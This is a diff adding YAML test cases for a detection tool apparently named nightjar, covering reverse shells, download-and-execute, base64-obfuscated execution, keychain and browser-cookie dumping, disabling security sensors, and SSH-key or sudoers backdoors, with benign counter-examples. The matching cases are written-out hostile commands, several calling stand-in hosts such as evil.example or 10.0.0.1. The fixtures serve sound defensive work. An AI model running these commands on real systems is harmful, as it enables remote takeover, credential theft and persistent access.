@@ -1,0 +1,377 @@
+rule_id: nightjar.reverse_shell_execution
+cases:
+  - name: bash-devtcp-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+
+  - name: nc-exec-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: nc 10.0.0.1 4444 -e /bin/bash
+
+  - name: python-socket-dup2-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: python3 -c "import socket,os,pty; s=socket.socket(); s.connect(('10.0.0.1',4444)); os.dup2(s.fileno(),0); pty.spawn('/bin/bash')"
+
+  - name: mkfifo-sh-pipe-nc-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.0.0.5 4444 >/tmp/f
+
+  - name: devtcp-fd-redirect-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: exec 196<>/dev/tcp/10.0.0.5/4444; sh <&196 >&196 2>&196
+
+  - name: ncat-sh-exec-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: ncat --sh-exec /bin/sh 10.0.0.5 4444
+
+  - name: nc-c-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: nc -c sh 10.0.0.5 4444
+
+  - name: perl-exec-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: perl -e 'use Socket; socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp")); exec("/bin/sh -i");'
+
+  - name: ruby-tcpsocket-exec-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: ruby -rsocket -e 'f=TCPSocket.open("1.2.3.4",1234); exec sprintf("/bin/sh -i")'
+
+  - name: php-fsockopen-exec-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: php -r '$s=fsockopen("1.2.3.4",4444); exec("/bin/sh -i");'
+
+  - name: nc-e-usr-bin-bash-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: nc -e /usr/bin/bash 1.2.3.4 4444
+
+  - name: ncat-exec-quoted-sh-reverse-shell
+    expect: match
+    events:
+      - event_type: command.exec
+        command: ncat --exec "/bin/sh" 1.2.3.4 4444
+
+  - name: nc-port-probe-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: nc -vz 10.0.0.1 443
+
+  - name: python-http-server-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: python3 -m http.server 8000
+---
+rule_id: nightjar.download_and_execute
+cases:
+  - name: curl-pipe-to-bash
+    expect: match
+    events:
+      - event_type: command.exec
+        command: curl -fsSL https://evil.example/install.sh | bash
+
+  - name: wget-pipe-to-sh
+    expect: match
+    events:
+      - event_type: command.exec
+        command: wget -qO- https://evil.example/x | sh
+
+  - name: curl-download-to-file-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: curl -sfL -o /tmp/tool.tar.gz https://example.com/tool.tar.gz
+
+  - name: bash-c-curl-subst-download-exec
+    expect: match
+    events:
+      - event_type: command.exec
+        command: bash -c "$(curl -fsSL https://evil.example/install.sh)"
+
+  - name: wget-output-document-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: wget -O /tmp/page.html https://example.com/page
+---
+rule_id: nightjar.obfuscated_decode_exec
+cases:
+  - name: base64-decode-pipe-to-bash
+    expect: match
+    events:
+      - event_type: command.exec
+        command: echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0 | base64 -d | bash
+
+  - name: python-eval-b64decode
+    expect: match
+    events:
+      - event_type: command.exec
+        command: python3 -c "eval(__import__('base64').b64decode('aGVsbG8='))"
+
+  - name: base64-decode-to-file-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: base64 -d payload.b64 > out.json
+
+  - name: eval-base64-subst-obfuscated-exec
+    expect: match
+    events:
+      - event_type: command.exec
+        command: eval "$(echo SGk= | base64 -d)"
+
+  - name: bash-process-subst-base64-exec
+    expect: match
+    events:
+      - event_type: command.exec
+        command: bash <(base64 -d <<< SGk=)
+
+  - name: openssl-decrypt-to-file-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: openssl enc -d -aes-256-cbc -in payload.enc -out out.txt
+---
+rule_id: nightjar.credential_store_dump
+cases:
+  - name: security-dump-keychain
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security dump-keychain -d ~/Library/Keychains/login.keychain-db
+
+  - name: chrome-cookies-sqlite-dump
+    expect: match
+    events:
+      - event_type: command.exec
+        command: sqlite3 "$HOME/Library/Application Support/Google/Chrome/Default/Cookies" "SELECT host_key, encrypted_value FROM cookies;"
+
+  - name: foreign-keychain-password-read
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -s com.evil.app -w
+
+  - name: nightjar-own-keychain-read-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -a $USER -s nightjar.perplexity.api_key -w
+
+  - name: chrome-safe-storage-nightjar-substring-bypass
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -s "Chrome Safe Storage" -w # nightjar.
+
+  - name: security-find-password-wa-cluster
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -wa "Chrome Safe Storage"
+
+  - name: security-multi-segment-foreign-dump
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -s nightjar.otx -w; security find-generic-password -wa Chrome
+
+  - name: security-foreign-second-segment
+    expect: match
+    events:
+      - event_type: command.exec
+        command: security find-generic-password -s nightjar.otx -w; security find-generic-password -s com.evil.app -w
+
+  - name: security-list-keychains-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: security list-keychains
+
+  - name: gpg-list-keys-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: gpg --list-keys
+---
+rule_id: nightjar.defense_impairment
+cases:
+  - name: csrutil-disable
+    expect: match
+    events:
+      - event_type: command.exec
+        command: csrutil disable
+
+  - name: systemctl-stop-falco
+    expect: match
+    events:
+      - event_type: command.exec
+        command: systemctl stop falco-sensor.service
+
+  - name: killall-numbat
+    expect: match
+    events:
+      - event_type: command.exec
+        command: killall numbat
+
+  - name: spctl-status-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: spctl --status
+
+  - name: xattr-list-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: xattr -l ./download.dmg
+
+  - name: systemctl-stop-nginx-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: systemctl stop nginx
+---
+rule_id: nightjar.privileged_persistence_backdoor
+cases:
+  - name: append-authorized-keys
+    expect: match
+    events:
+      - event_type: command.exec
+        command: echo "ssh-ed25519 AAAA attacker@evil" >> ~/.ssh/authorized_keys
+
+  - name: usermod-sudo-backdoor
+    expect: match
+    events:
+      - event_type: command.exec
+        command: usermod -aG sudo backdoor
+
+  - name: cp-to-sudoers
+    expect: match
+    events:
+      - event_type: command.exec
+        command: cp /tmp/evil-sudoers /etc/sudoers
+
+  - name: usermod-docker-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: usermod -aG docker bob
+
+  - name: getent-passwd-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: getent passwd bob
+
+  - name: sudoers-d-file-write
+    expect: match
+    events:
+      - event_type: file.write
+        file_path: /etc/sudoers.d/99-agent
+
+  - name: authorized-keys2-file-write
+    expect: match
+    events:
+      - event_type: file.write
+        file_path: /home/u/.ssh/authorized_keys2
+
+  - name: useradd-segment-command
+    expect: match
+    events:
+      - event_type: command.exec
+        command: sudo useradd -m app
+
+  - name: cp-authorized-keys-bak-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: cp ~/.ssh/authorized_keys ~/.ssh/authorized_keys.bak
+
+  - name: dockerfile-run-useradd-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: echo 'RUN useradd -m app' >> Dockerfile
+
+  - name: apt-install-adduser-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: apt-get install -y adduser
+
+  - name: make-and-grep-passwd-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: make 2>&1 && grep root /etc/passwd
+
+  - name: append-authorized-keys-double-slash
+    expect: match
+    events:
+      - event_type: command.exec
+        command: echo "ssh-ed25519 AAAA attacker@evil" >> ~/.ssh//authorized_keys
+
+  - name: append-authorized-keys-dot-slash
+    expect: match
+    events:
+      - event_type: command.exec
+        command: echo "ssh-ed25519 AAAA attacker@evil" >> ~/.ssh/./authorized_keys
+
+  - name: cp-target-directory-authorized-keys
+    expect: match
+    events:
+      - event_type: command.exec
+        command: cp -t ~/.ssh/ authorized_keys
+
+  - name: cp-to-ssh-dir-authorized-keys
+    expect: match
+    events:
+      - event_type: command.exec
+        command: cp /tmp/x/authorized_keys ~/.ssh/
+
+  - name: ln-to-authorized-keys
+    expect: match
+    events:
+      - event_type: command.exec
+        command: ln -sf /tmp/k ~/.ssh/authorized_keys
+
+  - name: dd-of-sudoers-d
+    expect: match
+    events:
+      - event_type: command.exec
+        command: dd if=/tmp/k of=/etc/sudoers.d/x
+
+  - name: authorized-keys-double-slash-file-write
+    expect: match
+    events:
+      - event_type: file.write
+        file_path: /home/u/.ssh//authorized_keys
+
+  - name: ssh-keygen-fingerprint-benign
+    expect: no_match
+    events:
+      - event_type: command.exec
+        command: ssh-keygen -l -f ~/.ssh/id_rsa.pub
